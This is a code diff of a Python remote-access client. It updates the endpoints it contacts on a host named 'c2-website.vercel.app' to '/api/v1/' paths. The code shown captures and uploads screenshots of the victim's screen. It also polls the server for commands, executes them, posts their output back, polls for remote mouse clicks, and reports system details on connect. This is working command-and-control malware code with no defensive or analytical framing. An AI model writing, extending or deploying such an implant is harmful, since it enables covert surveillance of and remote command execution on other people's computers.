@@ -108,7 +108,7 @@ def send_screenshot():
                 if current_hash != last_screen_hash:  # Only send if screen changed
                     last_screen_hash = current_hash
                     name = socket.gethostname()
-                    url = 'https://c2-website.vercel.app/screenshot'
+                    url = 'https://c2-website.vercel.app/api/v1/screenshot'
                     data = {'name': name, 'screenshot': screen_data}
                     requests.post(url, json=data, timeout=2)
         except Exception as e:
@@ -142,7 +142,7 @@ def check_commands():
     while True:
         try:
             name = socket.gethostname()
-            url = 'https://c2-website.vercel.app/get_command/{}'.format(name)
+            url = 'https://c2-website.vercel.app/api/v1/get_command/{}'.format(name)
             response = requests.get(url, timeout=5)
             data = response.json()
             
@@ -152,7 +152,7 @@ def check_commands():
                 output = execute_command(command)
                 
                 # Send output back
-                output_url = 'https://c2-website.vercel.app/command_output'
+                output_url = 'https://c2-website.vercel.app/api/v1/command_output'
                 output_data = {'computer': name, 'output': output}
                 requests.post(output_url, json=output_data, timeout=5)
         except Exception as e:
@@ -185,7 +185,7 @@ def check_clicks():
     while True:
         try:
             name = socket.gethostname()
-            url = 'https://c2-website.vercel.app/get_click/{}'.format(name)
+            url = 'https://c2-website.vercel.app/api/v1/get_click/{}'.format(name)
             response = requests.get(url, timeout=5)
             data = response.json()
 
@@ -219,7 +219,7 @@ def connect():
         'machine': system_info['machine'],
         'processor': system_info['processor']
     }
-    url = 'https://c2-website.vercel.app/connect'
+    url = 'https://c2-website.vercel.app/api/v1/connect'
     try:
         response = requests.post(url, json=data, timeout=10)
         print("Connected: {}".format(response.json()))
